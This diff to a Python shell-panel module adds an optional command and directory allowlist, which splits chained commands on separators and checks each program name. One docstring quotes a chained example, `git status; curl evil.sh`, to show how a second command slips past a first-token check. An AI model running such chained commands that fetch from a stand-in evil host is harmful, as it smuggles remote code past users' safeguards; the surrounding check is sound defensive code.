@@ -17,6 +17,7 @@ import time
 from pathlib import Path
 
 from core.panelpaths import DATA_DIR
+from core.paths import inside
 
 AUDIT_FILE = DATA_DIR / "shell-audit.log"
 AUDIT_MAX_BYTES = 4 * 1024 * 1024
@@ -82,6 +83,94 @@ def audit(event: dict) -> None:
             fh.write(json.dumps(record, ensure_ascii=False) + "\n")
     except Exception:  # noqa: BLE001
         pass
+
+
+# --------------------------------------------------------------------------
+# 可选白名单（都留空 = 不限制，保持默认行为）
+#   [shell] allow_commands = git, ls, python
+#   [shell] allow_dirs     = D:\work, /home/me/work
+# --------------------------------------------------------------------------
+_SEGMENT = re.compile(r"(?:;|&&|\|\||\||\n|\r)")
+_EXTS = (".exe", ".cmd", ".bat", ".com", ".ps1", ".sh")
+
+
+def parse_allow(raw) -> list[str]:
+    """把配置里的一行拆成条目。
+
+    分隔符只认**逗号 / 分号**，不按空白拆 —— Windows 路径本身带空格
+    （``C:\\Program Files\\Git``），按空白拆会把一条路径劈成两条。
+    """
+    text = str(raw or "").strip()
+    if not text:
+        return []
+    return [p.strip().strip('"').strip("'") for p in re.split(r"[,;]+", text) if p.strip()]
+
+
+def command_programs(command: str) -> list[str]:
+    """把命令按 ; && || | 换行 拆开，取每段第一个 token 的程序名。
+
+    只检查「第一个 token」不够：`git status; curl evil.sh` 的第一段是 git，
+    但第二段是真会执行的 curl。所以按分隔符逐段检查。
+    """
+    out = []
+    for segment in _SEGMENT.split(command or ""):
+        seg = segment.strip()
+        if not seg:
+            continue
+        # 带引号的路径可以含空格（Windows 很常见），先按引号取整段
+        if seg[0] in ('"', "'"):
+            close = seg.find(seg[0], 1)
+            first = seg[1:close] if close > 0 else seg[1:]
+        else:
+            first = seg.split()[0]
+        first = first.strip().strip('"').strip("'")
+        if not first:
+            continue
+        base = first.replace("\\", "/").rsplit("/", 1)[-1].lower()
+        for ext in _EXTS:
+            if base.endswith(ext):
+                base = base[: -len(ext)]
+                break
+        out.append(base)
+    return out
+
+
+def check_policy(command: str, workspace: str,
+                 allow_commands: list[str], allow_dirs: list[str]) -> dict | None:
+    """命中白名单限制就返回 {reason, error, hint}，否则 None。"""
+    if allow_commands:
+        allowed = {str(c).strip().lower() for c in allow_commands if str(c).strip()}
+        programs = command_programs(command)
+        bad = [p for p in programs if p not in allowed]
+        if bad:
+            return {
+                "reason": "command-not-allowed",
+                "error": f"命令不在白名单里：{bad[0]}",
+                "hint": "当前允许：" + "、".join(sorted(allowed))
+                        + "（改 [shell] allow_commands 可调整；留空表示不限制）",
+            }
+    if allow_dirs:
+        roots = [str(d) for d in allow_dirs if str(d).strip()]
+        target = str(workspace or "")
+        target_path = Path(target) if target else None
+        ok = False
+        for root in roots:
+            try:
+                # inside(root, target) 要 Path：传字符串会 AttributeError，
+                # 而异常若被吞掉就会变成「永远不在允许目录里」
+                if target_path is not None and inside(Path(root), target_path):
+                    ok = True
+                    break
+            except Exception:  # noqa: BLE001
+                continue
+        if not ok:
+            return {
+                "reason": "dir-not-allowed",
+                "error": f"工作区不在允许的目录里：{target}",
+                "hint": "当前允许：" + "；".join(roots)
+                        + "（改 [shell] allow_dirs 可调整；留空表示不限制）",
+            }
+    return None
 
 
 def tail(limit: int = 20) -> list[dict]:
